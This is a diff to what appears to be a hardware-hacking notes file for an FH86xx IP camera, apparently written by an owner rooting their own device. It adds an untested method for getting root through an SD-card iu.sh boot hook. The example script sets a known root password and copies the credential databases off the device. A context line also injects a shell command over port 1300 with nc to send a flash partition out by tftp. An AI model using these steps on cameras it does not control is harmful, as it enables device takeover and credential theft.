@@ -133,6 +133,46 @@ telnet <IP>        # login: root / TEMPPASS
 printf '<SYSTEM>cd /tmp; tftp -p -b 1400 -l /dev/mtdblock6 -r app.bin <LAPTOP> 6969 &</SYSTEM>' | nc <IP> 1300
 ```
 
+## Root via SD card (no network) — *untested*
+
+`app_init.sh` runs this at every boot, as **root**, before the app starts:
+
+```sh
+# sd upgrade
+if [ -d /mnt/sd/upgrade ] ; then
+    if [ -f /mnt/sd/upgrade/iu.sh ] ; then
+        cp /mnt/sd/upgrade/iu.sh /home/
+    fi
+    if [ -f /home/iu.sh ] ; then
+        chmod +x /home/iu.sh
+        /home/iu.sh -s          # <-- your script, as root
+    fi
+    rm -f /home/iu.sh
+fi
+```
+
+So a file at **`/mnt/sd/upgrade/iu.sh`** on a FAT microSD runs **as root at boot**, with no
+network and no password. This is the offline alternative to the port‑1300 channel, which
+needs the camera already on a LAN — in the vendor's AP‑setup mode only 8554 is open, so port
+1300 isn't reachable there. The SD hook works even on a camera that was never set up (dead app).
+
+Example `iu.sh` — set a known root password and copy the credential DBs onto the card:
+
+```sh
+#!/bin/sh
+echo "root:TEMPPASS" | chpasswd
+cp /app/userdata/ipc.db /mnt/sd/                          # RTSP / ONVIF users
+cp /app/userdata/ZJCONF/config/groupcfg.db /mnt/sd/       # owner token
+```
+
+Power on, remove the card, and decode the `.db` files on a PC (same obfuscation as the
+"Credentials" section above). The script re‑runs every boot while the card is in, so remove
+it when done.
+
+**Untested on this unit** — read from `app_init.sh` in the firmware dump, not yet run on
+hardware. Prior art: the `pingumacpenguin/FH86XX_Cameras` project documents the same `iu.sh`
+SD hook on related FH86xx cameras.
+
 ## The boot voice ("welcome to use. OK")
 
 The power‑on announcement is **two** clips, not one:
